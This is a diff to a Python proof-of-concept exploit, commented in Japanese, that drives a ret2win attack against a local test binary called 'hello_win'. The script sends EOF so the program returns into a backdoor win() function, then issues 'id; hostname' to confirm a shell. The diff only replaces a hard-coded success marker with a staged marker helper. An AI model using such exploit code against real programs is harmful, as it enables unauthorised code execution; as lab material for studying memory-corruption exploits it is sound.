@@ -1,5 +1,7 @@
 """exploit_win.py の段階。"""
 from .common import *  # noqa: F401,F403
+
+from . import marker as stage_marker
 # -*- coding: utf-8 -*-
 """
 hello_win ("ret2win" バックドア関数パターン) に対する PoC。
@@ -47,13 +49,14 @@ def main():
     read_for(m, 0.2)
     os.write(m, b"\x04")          # EOF → main ret → ret → win()
     time.sleep(0.3)
-    os.write(m, b"id; hostname; echo SHELL_VIA_RET2WIN\n")
+    os.write(m, f"id; hostname; echo {stage_marker(7)}\n".encode())
     time.sleep(0.4)
     out = read_for(m, 0.6)
     p.kill(); os.close(m); os.close(s)
 
     body = out.decode(errors="replace")
-    ok = "PWNED_RET2WIN" in body and ("uid=" in body or "SHELL_VIA_RET2WIN" in body)
+    # "PWNED_RET2WIN" は win() （C 側）の出力なので台帳の外。段階の判定は台帳の marker で見る。
+    ok = "PWNED_RET2WIN" in body and ("uid=" in body or stage_marker(7) in body)
     log.success("ret2win 結果:\n%s", body.strip())
     log.success("win() 到達 & シェル: %s", ok)
 
